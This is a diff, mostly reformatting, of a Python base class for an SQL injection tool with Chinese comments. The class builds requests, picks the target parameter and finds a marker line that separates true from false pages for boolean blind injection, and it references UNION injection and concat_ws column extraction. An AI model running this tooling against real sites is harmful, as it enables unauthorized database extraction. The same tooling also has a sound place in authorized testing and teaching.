@@ -9,7 +9,7 @@ SQL 注入基础类。
 
 职责：
     统一处理 HTTP 请求、参数解析、判断标志探测；
-    具体猜解流程由子类实现（Bool_sqli 布尔盲注、time_bool UNION 注入）。
+    具体猜解流程由子类实现（Bool_sqli 布尔盲注、union_injection 联合注入）。
 """
 
 import html
@@ -42,7 +42,7 @@ MIN_KEYWORD_LINE_LENGTH = 6
 
 DEFAULT_HEADERS = {
     "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 "
-                  "(KHTML, like Gecko) Chrome/120.0 Safari/537.36"
+    "(KHTML, like Gecko) Chrome/120.0 Safari/537.36"
 }
 
 
@@ -53,10 +53,24 @@ def configure_logging(level=DEFAULT_LOG_LEVEL, log_format=DEFAULT_LOG_FORMAT):
 
 class SQLInjection:
 
-    def __init__(self, url, body_type=DEFAULT_BODY_TYPE, method=DEFAULT_METHOD, headers=None,
-                 prefix=DEFAULT_PREFIX, suffix=DEFAULT_SUFFIX, table_name=None, columns=None,
-                 keyword=None, op=DEFAULT_OPERATOR, params_name=None, post_data=None,
-                 timeout=DEFAULT_TIMEOUT, max_length=DEFAULT_MAX_LENGTH, extra_params=None):
+    def __init__(
+        self,
+        url,
+        body_type=DEFAULT_BODY_TYPE,
+        method=DEFAULT_METHOD,
+        headers=None,
+        prefix=DEFAULT_PREFIX,
+        suffix=DEFAULT_SUFFIX,
+        table_name=None,
+        columns=None,
+        keyword=None,
+        op=DEFAULT_OPERATOR,
+        params_name=None,
+        post_data=None,
+        timeout=DEFAULT_TIMEOUT,
+        max_length=DEFAULT_MAX_LENGTH,
+        extra_params=None,
+    ):
         # body_type 决定 POST 请求体格式：form（默认）或 json；也兼容标准 Content-Type 写法
         body_type_value = str(body_type).strip().lower()
         if body_type_value in JSON_BODY_TYPES:
@@ -64,7 +78,9 @@ class SQLInjection:
         elif body_type_value in FORM_BODY_TYPES:
             self.body_type = "form"
         else:
-            raise ValueError(f"body_type 只能是 'form' 或 'json'，当前收到：{body_type}")
+            raise ValueError(
+                f"body_type 只能是 'form' 或 'json'，当前收到：{body_type}"
+            )
 
         self.logger = logging.getLogger(__name__)
 
@@ -80,25 +96,37 @@ class SQLInjection:
 
         if extra_params is None:
             self.extra_params = {}
-        elif isinstance(extra_params, dict):   # 内置函数 isinstance()：判断 extra_params 是否为字典
-            self.extra_params = dict(extra_params)   # 内置函数 dict()：复制字典，避免外部后续修改影响本对象
+        elif isinstance(
+            extra_params, dict
+        ):  # 内置函数 isinstance()：判断 extra_params 是否为字典
+            self.extra_params = dict(
+                extra_params
+            )  # 内置函数 dict()：复制字典，避免外部后续修改影响本对象
         else:
             raise ValueError(
                 f"extra_params 必须是字典，例如 {{'submit':'submit','login':'login'}},当前收到：{extra_params!r}"
             )
 
-        self.op = str(op).strip().upper()   # 内置函数 str()：把 op 转成字符串，避免传数字时 .strip() 报错
+        self.op = (
+            str(op).strip().upper()
+        )  # 内置函数 str()：把 op 转成字符串，避免传数字时 .strip() 报错
         if self.op not in SUPPORTED_OPERATORS:
             raise ValueError(f"op 只能是 AND 或 OR，当前收到：{op}")
 
         if columns is None:
-            self.columns = []       # 允许不传：UNION 注入只需要列数，不需要列名
+            self.columns = []  # 允许不传：UNION 注入只需要列数，不需要列名
         else:
-            if isinstance(columns, str):   # 内置函数 isinstance()：区分"单个列名"和"列名列表"
+            if isinstance(
+                columns, str
+            ):  # 内置函数 isinstance()：区分"单个列名"和"列名列表"
                 columns = [columns]
-            if any(not str(column).strip() for column in columns):   # 内置函数 any()：任意一个列名为空就报错
+            if any(
+                not str(column).strip() for column in columns
+            ):  # 内置函数 any()：任意一个列名为空就报错
                 raise ValueError(f"columns 中存在空列名：{columns}")
-            self.columns = [str(column).strip() for column in columns]   # 内置函数 str()：列名统一转成字符串
+            self.columns = [
+                str(column).strip() for column in columns
+            ]  # 内置函数 str()：列名统一转成字符串
 
         self.params_name = params_name
         self.target_param = None
@@ -120,7 +148,9 @@ class SQLInjection:
 
     def is_prefix(self):
         # 按 prefix 首字符猜测原条件真假：负号开头多为假，配合 OR 才有一真一假
-        prefix_value = str(self.prefix).strip()   # 内置函数 str()：prefix 统一转字符串，再判断首字符
+        prefix_value = str(
+            self.prefix
+        ).strip()  # 内置函数 str()：prefix 统一转字符串，再判断首字符
         baseline_false = prefix_value.startswith("-")
         if baseline_false and self.op == "AND":
             self.log_warning(
@@ -137,20 +167,26 @@ class SQLInjection:
         # 多列用 concat_ws(0x3a, 列1, 列2) 拼成 "值1:值2"，单列直接用列名
         if not self.columns:
             return None
-        if len(self.columns) > 1:   # 内置函数 len()：统计列数，决定用单列还是 concat_ws 拼接
+        if (
+            len(self.columns) > 1
+        ):  # 内置函数 len()：统计列数，决定用单列还是 concat_ws 拼接
             return f"concat_ws({COLUMN_SEPARATOR_HEX},{','.join(self.columns)})"
         return self.columns[0]
 
     def get_params_name(self):
         # 优先用手动传入的 params_name，否则从 URL 查询串或 POST 数据里解析
         if self.params_name:
-            if isinstance(self.params_name, str):   # 内置函数 isinstance()：判断传的是单个参数名还是列表
+            if isinstance(
+                self.params_name, str
+            ):  # 内置函数 isinstance()：判断传的是单个参数名还是列表
                 return [self.params_name]
-            return list(self.params_name)   # 内置函数 list()：把元组/列表统一转成列表
+            return list(self.params_name)  # 内置函数 list()：把元组/列表统一转成列表
 
         query_parameters = parse_qs(urlsplit(self.url).query, keep_blank_values=True)
         if query_parameters:
-            parameter_names = list(query_parameters.keys())   # 内置函数 list()：取 URL 中的全部参数名
+            parameter_names = list(
+                query_parameters.keys()
+            )  # 内置函数 list()：取 URL 中的全部参数名
             self.log_info(f"从 URL 解析到参数：{parameter_names}")
             return parameter_names
         if isinstance(self.post_data, dict) and self.post_data:
@@ -158,7 +194,9 @@ class SQLInjection:
             self.log_info(f"从 POST 数据解析到参数：{parameter_names}")
             return parameter_names
 
-        self.log_error(f"{self.url} 里没有查询参数，无法自动确定注入点，请手动传 params_name，例如 params_name='id'")
+        self.log_error(
+            f"{self.url} 里没有查询参数，无法自动确定注入点，请手动传 params_name，例如 params_name='id'"
+        )
         raise ValueError("URL 没有查询参数，请手动传入 params_name")
 
     def _resolve_param(self):
@@ -167,14 +205,18 @@ class SQLInjection:
             return self.target_param
         parameter_names = self.get_params_name()
         self.target_param = parameter_names[0]
-        if len(parameter_names) > 1:   # 内置函数 len()：判断是否不止一个参数
-            self.log_warning(f"有多个参数 {parameter_names}，默认只用第一个 {self.target_param}")
+        if len(parameter_names) > 1:  # 内置函数 len()：判断是否不止一个参数
+            self.log_warning(
+                f"有多个参数 {parameter_names}，默认只用第一个 {self.target_param}"
+            )
         return self.target_param
 
     @property
     def session(self):
         # 每个线程各持有一个 Session，复用 TCP 连接；盲注请求量大，复用能明显提速
-        session = getattr(self.local, "session", None)   # 内置函数 getattr()：取线程本地 session，不存在时返回 None 而不报错
+        session = getattr(
+            self.local, "session", None
+        )  # 内置函数 getattr()：取线程本地 session，不存在时返回 None 而不报错
         if session is None:
             session = requests.Session()
             session.trust_env = False
@@ -230,7 +272,9 @@ class SQLInjection:
     def reflects(line, *payload):
         # payload 可能以原文、HTML 实体、URL 编码三种形态回显，任意一种命中就算回显
         plain = html.unescape(line)
-        return any(p in line or p in plain or quote(p, safe="") in line for p in payload)   # 内置函数 any()：三种回显形态任意一种命中即返回 True
+        return any(
+            p in line or p in plain or quote(p, safe="") in line for p in payload
+        )  # 内置函数 any()：三种回显形态任意一种命中即返回 True
         # 等价写法：
         # for item in payload:
         #     if item in line:
@@ -271,18 +315,25 @@ class SQLInjection:
             return None
 
         true_lines = self._visible_lines(true_response_first.text)
-        true_lines_again = set(self._visible_lines(true_response_second.text))   # 内置函数 set()：把行列表转成集合，后续 O(1) 判断某行是否存在
-        false_lines = (set(self._visible_lines(false_response_first.text))
-                       | set(self._visible_lines(false_response_second.text)))   # 内置函数 set()：两次假页面的行合并成集合，便于排除
+        true_lines_again = set(
+            self._visible_lines(true_response_second.text)
+        )  # 内置函数 set()：把行列表转成集合，后续 O(1) 判断某行是否存在
+        false_lines = set(self._visible_lines(false_response_first.text)) | set(
+            self._visible_lines(false_response_second.text)
+        )  # 内置函数 set()：两次假页面的行合并成集合，便于排除
 
         for line in true_lines:
-            if len(line) < MIN_KEYWORD_LINE_LENGTH:   # 内置函数 len()：过短的行（如 "1"）容易误判，直接跳过
+            if (
+                len(line) < MIN_KEYWORD_LINE_LENGTH
+            ):  # 内置函数 len()：过短的行（如 "1"）容易误判，直接跳过
                 continue
             if self.reflects(line, true_payload, false_payload):
                 continue
             if line in true_lines_again and line not in false_lines:
                 self.target_param = param
-                self.log_info(f"[+] 参数 {self.target_param} 存在布尔盲注，判断标志：{line}")
+                self.log_info(
+                    f"[+] 参数 {self.target_param} 存在布尔盲注，判断标志：{line}"
+                )
                 return line
 
         self.log_warning(f"参数 {param}：没找到稳定且有区分度的判断标志")
@@ -298,8 +349,10 @@ class SQLInjection:
                 self.log_info(f"[+] 参数 {param} 存在布尔盲注，判断标志：{keyword}")
                 return keyword
 
-        self.log_error("所有参数都试过了，没找到判断标志。可以自己在构造时传 keyword='页面里的某段文字'")
+        self.log_error(
+            "所有参数都试过了，没找到判断标志。可以自己在构造时传 keyword='页面里的某段文字'"
+        )
         return None
 
 
-
+# 盲注的猜解流程已拆分到 Bool_sqli.py 的 BoolSQLi.blind_sql()
